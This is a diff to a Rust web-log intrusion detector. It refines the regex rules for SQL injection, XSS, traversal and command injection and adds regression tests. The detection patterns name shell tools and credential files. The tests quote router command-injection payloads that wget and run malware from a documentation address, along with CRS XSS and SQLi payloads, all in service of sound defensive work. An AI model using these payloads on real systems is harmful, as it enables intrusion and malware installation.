@@ -81,10 +81,25 @@ fn re_line() -> &'static Regex {
 
 /// URL decoding (%xx), invalid sequences are left as they are.
 fn url_decode(s: &str) -> String {
+    decode(s, false)
+}
+
+/// URL decoding of a query value in form encoding: additionally `+` → space (0.9.13; browsers, curl
+/// `--data-urlencode` and many scanners write spaces as `+`)
+fn form_decode(s: &str) -> String {
+    decode(s, true)
+}
+
+fn decode(s: &str, plus: bool) -> String {
     let b = s.as_bytes();
     let mut out = Vec::with_capacity(b.len());
     let mut i = 0;
     while i < b.len() {
+        if plus && b[i] == b'+' {
+            out.push(b' ');
+            i += 1;
+            continue;
+        }
         if b[i] == b'%' && i + 2 < b.len() {
             // %00 is left as is (a null character breaks database/JSON and is an attack pattern anyway)
             if let Some(v) = s.get(i + 1..i + 3).and_then(|h| u8::from_str_radix(h, 16).ok()).filter(|v| *v != 0) {
@@ -299,31 +314,149 @@ pub fn scanner_path(path: &str) -> bool {
 /// such as SQL injection, XSS, path traversal, command/code injection and known attack tools (comparison run 05.12.2026:
 /// 0 of 20 OWASP CRS tests recognised). Only what is in the access log (no request bodies, no other headers).
 /// Result: short kind for the statistics; the central server blocks such an IP with the measure "web scanner".
+///
+/// 0.9.13: the patterns are checked on the path and on **every query parameter on its own** (the raw query split at
+/// `&`, each `key=value` decoded twice; with `+` also in form encoding), no longer on path + whole query as one text –
+/// the `&` between two parameters is no command chaining (live 07.12.2026: `…&ids%5B%5D=4824…`, Joomla `…&id=5` were
+/// `[attack:command]`). An `&` inside a value (`%26`) still counts.
 pub fn attack_pattern(r: &Req) -> Option<&'static str> {
+    let path = url_decode(&r.path);
+    let (plain, form) = query_parts(&r.query);
+    let q = url_decode(&url_decode(&r.query));
+    // the 0.9.12 text (path + whole query): all rules except `command` keep matching on it as well, so nothing that
+    // 0.9.12 recognised is lost – a payload split by the first `?` (`GET /<?php echo 1;?>`) or spanning a raw `&`
+    // (review 07.12.2026); only the `&`-as-operator part of `command` is judged per parameter
+    let joined = if q.is_empty() { None } else { Some(format!("{path}?{q}")) };
+    for (k, re) in base_rules() {
+        // form encoding turns `+%26+` into " & " – a lone `&` between blanks in free text is no background job
+        let form_re = if *k == "command" { command_form() } else { re };
+        let whole = *k != "command" && joined.as_deref().is_some_and(|j| re.is_match(j));
+        if whole || re.is_match(&path) || plain.iter().any(|p| re.is_match(p)) || form.iter().any(|p| form_re.is_match(p)) {
+            return Some(k);
+        }
+        // CGI programs that read QUERY_STRING unsplit (routers, `?1.1.1.1&wget …`): a raw `&` before a command still
+        // counts unless the word is a parameter name (`&id=5`, `&cat[]=3`)
+        if *k == "command" && !q.is_empty() && amp_command().is_match(&q) {
+            return Some(k);
+        }
+    }
+    // narrow additions only in query values (0.9.13, CRS 930100-2, 930120-4, 942140-1); scanners requesting such paths
+    // stay probing statistics with a threshold
+    let db_tool = db_tool(&r.path) && (200..400).contains(&r.status);
+    for (k, re) in query_rules() {
+        // database tools (Adminer, phpMyAdmin, phpPgAdmin) name system catalogs in their own URLs once logged in
+        if db_tool && *k == "sqli" {
+            continue;
+        }
+        if plain.iter().chain(form.iter()).any(|p| re.is_match(p)) {
+            return Some(k);
+        }
+    }
+    ua_tool().is_match(&r.ua).then_some("tool")
+}
+
+/// Command verbs after a shell operator (shared by the command patterns)
+const VERBS: &str = "id|uname|whoami|cat|ls|wget|curl|nc|ncat|bash|sh|python3?|perl|ping|nslookup|echo";
+
+fn compile(list: Vec<(&'static str, String)>) -> Vec<(&'static str, Regex)> {
+    list.into_iter().map(|(k, re)| (k, Regex::new(&format!("(?i){re}")).unwrap())).collect()
+}
+
+fn base_rules() -> &'static [(&'static str, Regex)] {
     static R: OnceLock<Vec<(&'static str, Regex)>> = OnceLock::new();
+    R.get_or_init(|| {
+        compile(vec![
+            ("sqli", r"\bunion\b[\s(+/*]+(?:all[\s(+/*]+)?select\b|\binformation_schema\b|\b(?:sleep|benchmark|pg_sleep|extractvalue|updatexml)\s*\(|'\s*(?:or|and)\s+'?\w+'?\s*=\s*'?\w|\bwaitfor\s+delay\b|;\s*(?:drop|shutdown)\s".into()),
+            ("xss", r"<\s*/?\s*script|<[^>]*\bon[a-z]{3,}\s*=|javascript\s*:|document\s*\.\s*(?:cookie|domain|write)|\balert\s*\(|<\s*(?:iframe|object|embed)\b".into()),
+            // "(^|[^.]).." : shortened links ".../" that crawlers request are not traversal (live logs 05.12.2026)
+            ("traversal", r"(?:^|[^.])\.\.[/\\]|/etc/(?:passwd|shadow|group|hosts)\b|/proc/self/|\b(?:php|file|expect|phar|zip|data|glob)://|\\windows\\|boot\.ini".into()),
+            // 0.9.13: `${IFS}` (blank replacement in shell injections) counts on its own
+            ("command", format!(r"(?:[;|`&]|\$\()\s*(?:{VERBS})\b|/bin/(?:ba|z|da|k)?sh\b|\$\{{jndi:|\(\)\s*\{{\s*:\s*;\s*\}}|\$\{{IFS\}}")),
+            ("code", r"\b(?:base64_decode|eval|assert|system|passthru|shell_exec|proc_open|popen|phpinfo|file_get_contents|fsockopen)\s*\(|<\?php|allow_url_include|auto_prepend_file".into()),
+        ])
+    })
+}
+
+/// `command` for form-decoded values: `&&`, `x&id`, `x &id` count, a lone `&` between blanks ("rock & cat") does not
+fn command_form() -> &'static Regex {
+    static R: OnceLock<Regex> = OnceLock::new();
+    R.get_or_init(|| {
+        Regex::new(&format!(
+            r"(?i)(?:[;|`]|\$\(|&&|(?:^|[^\s&])&)\s*(?:{VERBS})\b|&(?:{VERBS})\b|/bin/(?:ba|z|da|k)?sh\b|\$\{{jndi:|\(\)\s*\{{\s*:\s*;\s*\}}|\$\{{IFS\}}"
+        ))
+        .unwrap()
+    })
+}
+
+/// raw `&` + command verb in the whole decoded query, unless the verb is a parameter name (followed by `=`, `[`, or a
+/// `.`/`-` name part up to `=`, `[` or `&`: `&id.x=12`); `&python3.8 -c`, `&nc.traditional -e` still count (review 07.12.2026)
+fn amp_command() -> &'static Regex {
+    static R: OnceLock<Regex> = OnceLock::new();
+    R.get_or_init(|| Regex::new(&format!(r"(?i)&\s*(?:{VERBS})(?:[^\w=\[.\-]|$|[.\-][\w.\-]*[^\w=\[.\-&])")).unwrap())
+}
+
+/// Checked only on query values (0.9.13)
+fn query_rules() -> &'static [(&'static str, Regex)] {
+    static R: OnceLock<Vec<(&'static str, Regex)>> = OnceLock::new();
+    R.get_or_init(|| {
+        compile(vec![
+            // two or more "..." segments in a row, Windows system INI files (CRS 930100-2), secret files of a home folder
+            // with path context – a bare key file name (search for "id_rsa") does not count (CRS 930120-4)
+            ("traversal", r"(?:\.{3,}[/\\]+){2}|\b(?:win|system)\.ini\b|(?:^|[=/\\~])\.ssh[/\\](?:id_[a-z0-9]+|authorized_keys2?)\b|(?:^|[=/\\~])\.(?:bash|zsh|sh|ash|mysql|psql)_history\b|(?:^|[=/\\~])\.aws[/\\]credentials\b".into()),
+            // system catalogs and user tables of PostgreSQL, MySQL, MSSQL, Access, SQLite (CRS 942140-1) – like
+            // information_schema in `sqli`
+            ("sqli", r"\b(?:pg_catalog|pg_shadow|pg_user|pg_authid|mysql\.user|sys\.(?:objects|sql_logins|server_principals)|sysobjects|msysobjects|msysaccessobjects|sqlite_master)\b".into()),
+        ])
+    })
+}
+
+fn ua_tool() -> &'static Regex {
     static UA: OnceLock<Regex> = OnceLock::new();
-    let rules = R.get_or_init(|| {
-        [
-            ("sqli", r"\bunion\b[\s(+/*]+(?:all[\s(+/*]+)?select\b|\binformation_schema\b|\b(?:sleep|benchmark|pg_sleep|extractvalue|updatexml)\s*\(|'\s*(?:or|and)\s+'?\w+'?\s*=\s*'?\w|\bwaitfor\s+delay\b|;\s*(?:drop|shutdown)\s"),
-            ("xss", r"<\s*/?\s*script|<[^>]*\bon[a-z]{3,}\s*=|javascript\s*:|document\s*\.\s*(?:cookie|domain|write)|\balert\s*\(|<\s*(?:iframe|object|embed)\b"),
-            // "(^|[^.])..": shortened links "…/.../…" that crawlers request are not traversal (live logs 05.12.2026)
-            ("traversal", r"(?:^|[^.])\.\.[/\\]|/etc/(?:passwd|shadow|group|hosts)\b|/proc/self/|\b(?:php|file|expect|phar|zip|data|glob)://|\\windows\\|boot\.ini"),
-            ("command", r"(?:[;|`&]|\$\()\s*(?:id|uname|whoami|cat|ls|wget|curl|nc|ncat|bash|sh|python3?|perl|ping|nslookup|echo)\b|/bin/(?:ba|z|da|k)?sh\b|\$\{jndi:|\(\)\s*\{\s*:\s*;\s*\}"),
-            ("code", r"\b(?:base64_decode|eval|assert|system|passthru|shell_exec|proc_open|popen|phpinfo|file_get_contents|fsockopen)\s*\(|<\?php|allow_url_include|auto_prepend_file"),
-        ]
-        .into_iter()
-        .map(|(k, re)| (k, Regex::new(&format!("(?i){re}")).unwrap()))
-        .collect()
-    });
-    let ua = UA.get_or_init(|| {
+    UA.get_or_init(|| {
         Regex::new(r"(?i)\b(?:nikto|sqlmap|nmap scripting engine|masscan|dirbuster|gobuster|wpscan|nuclei|acunetix|nessus|openvas|w3af|havij|arachni|skipfish|zmeu|ffuf|feroxbuster|wfuzz|jaeles|commix|fimap|netsparker|whatweb)\b|\$\{jndi:|\(\)\s*\{\s*:\s*;\s*\}").unwrap()
+    })
+}
+
+/// Database tools in the webroot – their own URLs carry catalog names (`?ns=pg_catalog`)
+fn db_tool(path: &str) -> bool {
+    let l = path.to_ascii_lowercase();
+    ["phpmyadmin", "/pma/", "adminer", "phppgadmin"].iter().any(|t| l.contains(t))
+}
+
+/// Query split at the raw `&` (no cap on the count: the query is cut at 200 characters anyway, and a cap of 64 let dummy
+/// parameters hide the payload – review 07.12.2026): every `key=value`
+/// decoded twice, and – if it contains `+` – once more in form encoding
+fn query_parts(q: &str) -> (Vec<String>, Vec<String>) {
+    let (mut plain, mut form) = (Vec::new(), Vec::new());
+    for seg in q.split('&').filter(|s| !s.is_empty()) {
+        plain.push(url_decode(&url_decode(seg)));
+        if seg.contains('+') {
+            form.push(url_decode(&form_decode(seg)));
+        }
+    }
+    (plain, form)
+}
+
+/// The pattern check of agent 0.9.12 (path + whole query as one text) – only for regression tests and the replay tool
+/// (`examples/weblog_replay.rs`), never called by the agent
+#[doc(hidden)]
+pub fn attack_pattern_0912(r: &Req) -> Option<&'static str> {
+    static R: OnceLock<Vec<(&'static str, Regex)>> = OnceLock::new();
+    let rules = R.get_or_init(|| {
+        compile(vec![
+            ("sqli", r"\bunion\b[\s(+/*]+(?:all[\s(+/*]+)?select\b|\binformation_schema\b|\b(?:sleep|benchmark|pg_sleep|extractvalue|updatexml)\s*\(|'\s*(?:or|and)\s+'?\w+'?\s*=\s*'?\w|\bwaitfor\s+delay\b|;\s*(?:drop|shutdown)\s".into()),
+            ("xss", r"<\s*/?\s*script|<[^>]*\bon[a-z]{3,}\s*=|javascript\s*:|document\s*\.\s*(?:cookie|domain|write)|\balert\s*\(|<\s*(?:iframe|object|embed)\b".into()),
+            ("traversal", r"(?:^|[^.])\.\.[/\\]|/etc/(?:passwd|shadow|group|hosts)\b|/proc/self/|\b(?:php|file|expect|phar|zip|data|glob)://|\\windows\\|boot\.ini".into()),
+            ("command", r"(?:[;|`&]|\$\()\s*(?:id|uname|whoami|cat|ls|wget|curl|nc|ncat|bash|sh|python3?|perl|ping|nslookup|echo)\b|/bin/(?:ba|z|da|k)?sh\b|\$\{jndi:|\(\)\s*\{\s*:\s*;\s*\}".into()),
+            ("code", r"\b(?:base64_decode|eval|assert|system|passthru|shell_exec|proc_open|popen|phpinfo|file_get_contents|fsockopen)\s*\(|<\?php|allow_url_include|auto_prepend_file".into()),
+        ])
     });
     let q = url_decode(&url_decode(&r.query));
     let text = if q.is_empty() { url_decode(&r.path) } else { format!("{}?{q}", url_decode(&r.path)) };
     if let Some((k, _)) = rules.iter().find(|(_, re)| re.is_match(&text)) {
         return Some(k);
     }
-    ua.is_match(&r.ua).then_some("tool")
+    ua_tool().is_match(&r.ua).then_some("tool")
 }
 
 /// A risky action in the backend of a web application, recognised from method, path and query of a successful
@@ -446,6 +579,12 @@ impl Analyzer {
     }
 
     pub fn feed(&mut self, r: &Req, log: &str) -> Vec<Out> {
+        self.feed_checked(r, log, attack_pattern(r))
+    }
+
+    /// `feed` with the result of `attack_pattern` already known (0.9.13: checked once per line, also used for the
+    /// proxy share)
+    pub fn feed_checked(&mut self, r: &Req, log: &str, attack: Option<&'static str>) -> Vec<Out> {
         let mut out = Vec::new();
         let ok = (200..300).contains(&r.status);
         let site = if r.vhost.is_empty() { String::new() } else { format!(" on {}", r.vhost) };
@@ -554,7 +693,7 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
         }
         // Probing: attack patterns (any status – an attack answered with 200 is still an attack), scanner paths and
         // non-existent PHP files (4xx) count only for the statistics
-        if let Some(kind) = attack_pattern(r) {
+        if let Some(kind) = attack {
             self.probe_attack(r, kind);
         } else if (400..500).contains(&r.status) && sensitive(&r.path).is_none() && (scanner_path(&r.path) || (r.status == 404 && is_php(&r.path))) {
             self.probe(r);
@@ -979,8 +1118,9 @@ pub fn run(stop: Arc<AtomicBool>, recent: Arc<RecentPhp>, emit: impl Fn(Out)) {
                 let out = tyrosd_core::guard::isolated("access-log line", || {
                     let r = parse_line(&line)?;
                     // share of the requests per address (proxy protection before IP blocks)
-                    share::note(&r, r.status >= 400 || attack_pattern(&r).is_some());
-                    Some(az.feed(&r, &log))
+                    let attack = attack_pattern(&r);
+                    share::note(&r, r.status >= 400 || attack.is_some());
+                    Some(az.feed_checked(&r, &log, attack))
                 });
                 for o in out.flatten().into_iter().flatten() {
                     emit(o);
@@ -1093,6 +1233,204 @@ mod tests {
         ] {
             assert_eq!(attack_pattern(&req(t, "Mozilla/5.0 (Windows NT 10.0; Win64; x64)")), None, "{t}");
         }
+    }
+
+    /// CRS v4.31.0 tests recognised by 0.9.12 in the purple run of 07.12.2026 (access log of the test server)
+    const CRS_DETECTED: &[(&str, &str, &str)] = &[
+        ("crs-913100-1", "tool", r##"203.0.113.50 - - [07/Dec/2026:08:51:24 +0000] "GET /get HTTP/1.1" 404 451 "-" "Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 5.1; SV1; .NET CLR 2.0.50727) Havij""##),
+        ("crs-913100-2", "tool", r##"203.0.113.50 - - [07/Dec/2026:08:52:25 +0000] "GET /get HTTP/1.1" 404 451 "-" "Arachni/0.2.1""##),
+        ("crs-913100-4", "tool", r##"203.0.113.50 - - [07/Dec/2026:08:53:33 +0000] "GET /get HTTP/1.1" 404 451 "-" "nessus""##),
+        ("crs-930110-2", "traversal", r##"203.0.113.50 - - [07/Dec/2026:08:55:57 +0000] "GET /get?arg=../../../etc/passwd HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-930120-1", "traversal", r##"203.0.113.50 - - [07/Dec/2026:08:57:04 +0000] "GET /get/index.php?file=News&op=../../../../../boot.ini%00 HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-932160-1", "traversal", r##"203.0.113.50 - - [07/Dec/2026:08:58:31 +0000] "GET /get?932160-1=cat%20/etc/passwd HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-941100-1", "xss", r##"203.0.113.50 - - [07/Dec/2026:09:00:29 +0000] "GET /get/demo/xss/xml/vuln.xml.php?input=<script+xmlns=\"http://www.w3.org/1999/xhtml\">setTimeout(\"top.frame2.location=\"javascript:(function+()+{var+x+=+document.createElement(\\\\\"script\\\\\");x.src+=+\\\\\"//sdl.me/popup.js?//\\\\\";document.childNodes\\\\[0\\\\].appendChild(x);}());\"\",1000)</script>&// HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-941100-2", "xss", r##"203.0.113.50 - - [07/Dec/2026:09:01:36 +0000] "GET /get/char_test?mime=text/xml&body=%3Cx:script%20xmlns:x=%22http://www.w3.org/1999/xhtml%22%20src=%22data:,alert(1)%22%20/%3E HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-941110-2", "xss", r##"203.0.113.50 - - [07/Dec/2026:09:03:10 +0000] "GET /get?x=<script+>alert(1);</script> HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-941160-1", "xss", r##"203.0.113.50 - - [07/Dec/2026:09:04:18 +0000] "GET /get/demo/xss/xml/vuln.xml.php?input=<script+xmlns=\"http://www.w3.org/1999/xhtml\">setTimeout(\"top.frame2.location=\"javascript:(function+()+{var+x+=+document.createElement(\\\\\"script\\\\\");x.src+=+\\\\\"//sdl.me/popup.js?//\\\\\";document.childNodes\\\\[0\\\\].appendChild(x);}());\"\",1000)</script>&// HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-941160-2", "xss", r##"203.0.113.50 - - [07/Dec/2026:09:05:26 +0000] "GET /get/char_test?mime=text/xml&body=%3Cx:script%20xmlns:x=%22http://www.w3.org/1999/xhtml%22%20src=%22data:,alert(1)%22%20/%3E HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+    ];
+    /// CRS tests with the payload visible in the query that 0.9.12 missed (0.9.13: O-1, O-2, O-3)
+    const CRS_NEW: &[(&str, &str, &str)] = &[
+        ("crs-930100-2", "traversal", r##"203.0.113.50 - - [07/Dec/2026:08:55:06 +0000] "GET /get?foo=.../.../WINDOWS/win.ini HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-930120-4", "traversal", r##"203.0.113.50 - - [07/Dec/2026:08:58:06 +0000] "GET /get?foo=arg&path_comp=.ssh/id_rsa HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+        ("crs-942140-1", "sqli", r##"203.0.113.50 - - [07/Dec/2026:09:07:24 +0000] "GET /get?sql_table=pg_catalog HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##),
+    ];
+    /// header/cookie/body tests: the access log only shows the bare request - must stay without a hit (no test gaming)
+    const CRS_INVISIBLE: &[&str] = &[
+        r##"203.0.113.50 - - [07/Dec/2026:08:54:40 +0000] "GET /get HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##,
+        r##"203.0.113.50 - - [07/Dec/2026:09:06:34 +0000] "POST /post HTTP/1.1" 404 451 "-" "OWASP CRS test agent""##,
+    ];
+
+    fn line(target: &str, status: u16) -> Req {
+        parse_line(&format!(r#"203.0.113.5 - - [07/Dec/2026:10:00:00 +0100] "GET {target} HTTP/1.1" {status} 10 "-" "Mozilla/5.0""#)).unwrap()
+    }
+
+    /// 0.9.13 regression guard: every CRS test that 0.9.12 recognised gives the same kind; the three visible ones that
+    /// were missed are recognised now; header/body tests stay invisible
+    #[test]
+    fn crs_websatz_still_detected_and_new() {
+        for (id, kind, l) in CRS_DETECTED {
+            let r = parse_line(l).unwrap_or_else(|| panic!("{id}: not parsed"));
+            assert_eq!(attack_pattern_0912(&r), Some(*kind), "{id}: 0.9.12 reference");
+            assert_eq!(attack_pattern(&r), Some(*kind), "{id}");
+        }
+        for (id, kind, l) in CRS_NEW {
+            let r = parse_line(l).unwrap();
+            assert_eq!(attack_pattern_0912(&r), None, "{id}: missed by 0.9.12");
+            assert_eq!(attack_pattern(&r), Some(*kind), "{id}");
+        }
+        for l in CRS_INVISIBLE {
+            assert_eq!(attack_pattern(&parse_line(l).unwrap()), None, "{l}");
+        }
+    }
+
+    /// real attacks seen in the fleet (addresses replaced by documentation addresses) – recognised by 0.9.12 and 0.9.13
+    #[test]
+    fn fleet_attacks_stay_detected() {
+        for (t, k) in [
+            ("/setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://203.0.113.7:8088/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1", "command"),
+            ("/shell?cd+/tmp;rm+-rf+*;wget+http://203.0.113.7/jaws;sh+/tmp/jaws", "command"),
+            ("/?x=;cd${IFS}/tmp;wget${IFS}http://203.0.113.7/a.sh;sh${IFS}a.sh", "command"),
+            ("/cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(id>`wget+-O-+http://203.0.113.7/t|sh`)", "command"),
+            ("/x$(echo${IFS}a)|/apps/index.php", "command"),
+            ("/wp-admin/admin-ajax.php?action=fetch_posts&id[where]=1)+AND+(SELECT+1+FROM+(SELECT(SLEEP(5)))x)--+-", "sqli"),
+            ("/ping.cgi?pingIpAddress=google.fr;wget%20http://203.0.113.7/x.sh%20-O%20/tmp/x.sh", "command"),
+            // CGI reading the raw query: `&` before a command is still a command
+            ("/cgi-bin/diag.cgi?1.1.1.1&wget+http://203.0.113.7/x", "command"),
+            ("/cgi-bin/diag.cgi?ip=1.1.1.1&&id", "command"),
+            // `&` encoded inside a value
+            ("/?host=127.0.0.1%26cat%20x", "command"),
+        ] {
+            let r = line(t, 404);
+            assert_eq!(attack_pattern_0912(&r), Some(k), "0.9.12 reference: {t}");
+            assert_eq!(attack_pattern(&r), Some(k), "{t}");
+        }
+        // only 0.9.13: `${IFS}` alone, `+` as blank (form encoding)
+        for (t, k) in [
+            ("/cgi-bin/x.cgi?cmd=wget${IFS}http://203.0.113.7/a", "command"),
+            ("/?q=1'+or+'1'='1", "sqli"),
+            ("/?host=127.0.0.1;+id", "command"),
+            ("/?host=127.0.0.1+%26%26+id", "command"),
+        ] {
+            assert_eq!(attack_pattern(&line(t, 404)), Some(k), "{t}");
+        }
+    }
+
+    /// live false positives (07.12.2026) and ordinary shop/CMS URLs: parameter separators are no command chaining
+    #[test]
+    fn parameters_are_no_command_chaining() {
+        for t in [
+            "/api/automationen/board?pipeline=beratung&ids%5B%5D=4824&ids%5B%5D=3282&ids%5B%5D=4678&ids%5B%5D=4592",
+            "/api/automationen/board?pipeline=beratung&id=4824&ls=1&cat=3&sh=2&echo=1",
+            "/index.php?option=com_content&view=article&id=5",
+            "/index.php?option=com_content&id=5&view=article&catid=2",
+            "/shop/?add-to-cart=123&quantity=1",
+            "/?wc-ajax=get_refreshed_fragments",
+            "/shop/?orderby=price&paged=2",
+            "/product-category/toys/?orderby=popularity&id=12&cat=4",
+            "/listing?order=name-asc&p=2&id=7",
+            "/widgets/cms/navigation/abc?order=topseller&p=2&properties=a|b",
+            "/?s=dogs+%26+cat&post_type=product",
+            "/?s=rock+%26+roll+%26+cat+stevens",
+            "/?a=1&id[]=4&id[]=5",
+            "/?x=1&id.x=12&id.y=7",
+            "/?s=how+to+protect+id_rsa+keys",
+            "/?s=.ssh+folder+permissions",
+            "/?q=pg_catalog_docs",
+            "/blog/hyde-park.../little-haiti?ref=a",
+            "/?s=wait...+what",
+        ] {
+            assert_eq!(attack_pattern(&line(t, 200)), None, "{t}");
+        }
+        // what 0.9.12 got wrong here
+        assert_eq!(attack_pattern_0912(&line("/index.php?option=com_content&view=article&id=5", 200)), Some("command"));
+        assert_eq!(attack_pattern_0912(&line("/api/automationen/board?pipeline=beratung&id=4824&ls=1&cat=3&sh=2&echo=1", 200)), Some("command"));
+    }
+
+    /// database tools: system catalogs in their own URLs (2xx/3xx) are no attack; the same request answered 404 (scanner) is
+    #[test]
+    fn catalog_names_and_db_tools() {
+        for t in ["/adminer.php?pgsql=localhost&username=postgres&db=app&ns=pg_catalog", "/phpmyadmin/sql.php?db=mysql&table=user&sql_query=SELECT+*+FROM+mysql.user",
+            "/phppgadmin/redirect.php?subject=schema&schema=pg_catalog"] {
+            assert_eq!(attack_pattern(&line(t, 200)), None, "{t}");
+            assert_eq!(attack_pattern(&line(t, 302)), None, "{t}");
+            assert_eq!(attack_pattern(&line(t, 404)), Some("sqli"), "{t}");
+        }
+        for t in ["/?t=pg_shadow", "/?table=sqlite_master", "/?x=1+from+sys.objects", "/item?id=1;select+*+from+pg_user"] {
+            assert_eq!(attack_pattern(&line(t, 200)), Some("sqli"), "{t}");
+        }
+        // unchanged: information_schema/union select counted on DB tool paths as before (no weakening)
+        assert_eq!(attack_pattern(&line("/adminer.php?db=information_schema", 200)), Some("sqli"));
+        // only in the query, never in the path (path probing stays statistics with a threshold)
+        assert_eq!(attack_pattern(&line("/pg_catalog/", 404)), None);
+        assert_eq!(attack_pattern(&line("/.ssh/id_rsa", 404)), None);
+        assert_eq!(attack_pattern(&line("/static/win.ini", 404)), None);
+    }
+
+    #[test]
+    fn home_files_and_dots_in_query_values() {
+        for t in ["/?f=.ssh/id_ed25519", "/?f=/root/.ssh/authorized_keys", "/?f=~/.bash_history", "/?file=../.aws/credentials", "/?p=....//....//etc",
+            "/?f=.../.../x", "/?f=c:/windows/system.ini"] {
+            assert_eq!(attack_pattern(&line(t, 404)), Some("traversal"), "{t}");
+        }
+        for t in ["/?f=my.ssh.notes", "/?s=bash_history", "/?f=credentials.txt", "/?q=.../x"] {
+            assert_eq!(attack_pattern(&line(t, 404)), None, "{t}");
+        }
+    }
+
+    /// cost per call, 0.9.12 vs 0.9.13 (run: cargo test --release -p tyrosd-source-weblog -- --ignored --nocapture timing)
+    #[test]
+    #[ignore]
+    fn timing_attack_pattern() {
+        let mut reqs: Vec<Req> = CRS_DETECTED.iter().chain(CRS_NEW.iter()).map(|(_, _, l)| parse_line(l).unwrap()).collect();
+        for t in ["/", "/wp-content/themes/x/style.css?ver=6.4.2", "/index.php?option=com_content&view=article&id=5&Itemid=101",
+            "/shop/?orderby=price&paged=2&filter_color=red&query_type_color=or", "/?s=how+to+protect+my+server&post_type=post",
+            "/api/automationen/board?pipeline=beratung&ids%5B%5D=4824&ids%5B%5D=3282&ids%5B%5D=4678&ids%5B%5D=4592", "/assets/app.js"] {
+            reqs.push(line(t, 200));
+        }
+        let n = 20_000;
+        for (name, f) in [("0.9.12", attack_pattern_0912 as fn(&Req) -> Option<&'static str>), ("0.9.13", attack_pattern)] {
+            let mut hits = 0;
+            let t0 = Instant::now();
+            for _ in 0..n {
+                for r in &reqs {
+                    hits += f(r).is_some() as usize;
+                }
+            }
+            let per = t0.elapsed().as_nanos() as f64 / (n * reqs.len()) as f64;
+            println!("{name}: {per:.0} ns per request ({} requests, {hits} hits)", n * reqs.len());
+        }
+    }
+
+    /// review 07.12.2026: forms 0.9.12 recognised that the per-parameter check alone lost – payload behind 64 dummy
+    /// parameters, a payload split by the first `?`, a dotted program after a raw `&`
+    #[test]
+    fn review_0913_no_lost_hits() {
+        let pad = "a&".repeat(64);
+        let target = format!("/cgi-bin/x.cgi?{pad}x=;wget+http://203.0.113.7/a");
+        let php = r#"203.0.113.50 - - [07/Dec/2026:10:00:00 +0000] "GET /<?php echo 1;?> HTTP/1.1" 404 10 "-" "x""#;
+        for (r, k) in [
+            (line(&target, 404), "command"),
+            (parse_line(php).unwrap(), "code"),
+            (line("/cgi-bin/diag.cgi?1.1.1.1&python3.8%20-c%20x", 404), "command"),
+            (line("/cgi-bin/diag.cgi?1.1.1.1&nc.traditional%20-e%20x", 404), "command"),
+            (line("/?q=<svg&onload=confirm(1)>", 404), "xss"),
+        ] {
+            assert_eq!(attack_pattern_0912(&r), Some(k), "0.9.12 reference: {}?{}", r.path, r.query);
+            assert_eq!(attack_pattern(&r), Some(k), "{}?{}", r.path, r.query);
+        }
+        for t in ["/?a=1&id.x=12&id.y=7", "/?x=1&cat.id=5", "/?x=1&id-token=5&sh.v=2"] {
+            assert_eq!(attack_pattern(&line(t, 200)), None, "{t}");
+        }
+    }
+
+    #[test]
+    fn form_decoding() {
+        assert_eq!(form_decode("a+b%2Bc"), "a b+c");
+        assert_eq!(url_decode("a+b"), "a+b");
+        let (plain, form) = query_parts("a=1+2&&b=%26&c");
+        assert_eq!(plain, vec!["a=1+2", "b=&", "c"]);
+        assert_eq!(form, vec!["a=1 2"]);
     }
 
     #[test]
